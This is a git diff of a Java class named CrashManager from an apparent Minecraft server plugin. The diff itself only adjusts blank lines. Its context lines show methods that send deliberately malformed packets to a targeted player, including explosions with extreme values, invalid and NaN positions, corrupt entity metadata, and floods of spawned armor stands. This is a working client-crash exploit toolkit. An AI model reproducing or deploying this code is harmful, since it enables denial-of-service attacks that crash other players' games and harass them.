@@ -3,6 +3,7 @@ package cn.aeth520.yuki.functionality.crash;
 import cn.aeth520.yuki.Yuki;
 import cn.aeth520.yuki.core.plugin.init.HookInit;
 import cn.aeth520.yuki.math.GenerateBigRate;
+
 import com.github.retrooper.packetevents.protocol.entity.data.EntityData;
 import com.github.retrooper.packetevents.protocol.entity.data.EntityDataTypes;
 import com.github.retrooper.packetevents.protocol.entity.type.EntityTypes;
@@ -32,7 +33,6 @@ public class CrashManager {
     private static final ConcurrentHashMap<Player, ScheduledFuture<?>> TASK_MAP = new ConcurrentHashMap<>();
     private static final ConcurrentHashMap<Player, List<Integer>> ENTITY_MAP = new ConcurrentHashMap<>();
 
-    
     public static void sendExplosion(Player target) {
         sendPacket(target, new WrapperPlayServerExplosion(
                 GenerateBigRate.generateVector3d(),
@@ -44,7 +44,6 @@ public class CrashManager {
                 Float.MAX_EXPONENT, Short.MAX_VALUE, false));
     }
 
-    
     public static void sendInvalidPosition(Player target) {
         sendPacket(target, new WrapperPlayServerPlayerPositionAndLook(
                 GenerateBigRate.generateInvalidDouble(),
@@ -58,8 +57,6 @@ public class CrashManager {
         ));
     }
 
-
-    
     public static void sendInvalidParticle(Player target) {
         sendPacket(target, new WrapperPlayServerParticle(
                 new Particle<>(ParticleTypes.DRAGON_BREATH),
@@ -71,7 +68,6 @@ public class CrashManager {
         ));
     }
 
-    
     public static void spawnArmorStands(Player target, int batchSize) {
         cancelExistingTask(target);
         ENTITY_MAP.put(target, Collections.synchronizedList(new ArrayList<>()));
@@ -94,7 +90,6 @@ public class CrashManager {
         }, 0, 1, TimeUnit.SECONDS));
     }
 
-    
     public static void sendCorruptNBT(Player target) {
         List<EntityData<?>> nbtData = new ArrayList<>(NBT_DATA_LIMIT);
         for (int i = 0; i < NBT_DATA_LIMIT; i++) {
@@ -103,7 +98,6 @@ public class CrashManager {
         sendPacket(target, new WrapperPlayServerEntityMetadata(-1, nbtData));
     }
 
-    
     public static void sendNANTeleport(Player target) {
         HookInit.getPacketEventsHook().sendPacket(target,
                 new WrapperPlayServerEntityTeleport(
@@ -114,14 +108,12 @@ public class CrashManager {
         );
     }
 
-    
     public static void sendEntityMeta(Player target) {
         List<EntityData<?>> metadata = new ArrayList<>();
         metadata.add(new EntityData(11, EntityDataTypes.INT, 1234567));
         metadata.add(new EntityData(12, EntityDataTypes.INT, 1234567));
         HookInit.getPacketEventsHook().sendPacket(target, new WrapperPlayServerEntityMetadata(target.getEntityId(), metadata));
     }
-
 
     public static void cleanupEntities(Player target) {
         List<Integer> entities = ENTITY_MAP.remove(target);
@@ -161,7 +153,6 @@ public class CrashManager {
                 target.getLocation().add(new Vector(x, y, z))
         );
     }
-
 
     private static void cancelExistingTask(Player target) {
         TASK_MAP.computeIfPresent(target, (k, v) -> {
